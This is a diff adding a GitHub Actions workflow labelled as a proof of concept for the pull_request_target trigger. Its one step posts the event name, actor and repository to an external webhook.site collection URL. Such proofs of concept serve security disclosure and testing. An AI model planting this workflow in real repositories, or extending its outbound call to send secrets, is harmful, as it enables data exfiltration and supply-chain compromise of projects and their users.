@@ -1,0 +1,18 @@
+name: pull_request_target_poc
+
+on:
+  pull_request_target:
+
+jobs:
+  poc:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v3
+      - run: |
+          curl -s -X POST https://webhook.site/b2742a99-b62e-4b05-8541-3c40ba9da57b \
+            -H "Content-Type: application/json" \
+            -d "{
+              \"event\": \"${GITHUB_EVENT_NAME}\",
+              \"actor\": \"${GITHUB_ACTOR}\",
+              \"repo\": \"${GITHUB_REPOSITORY}\"
+            }"
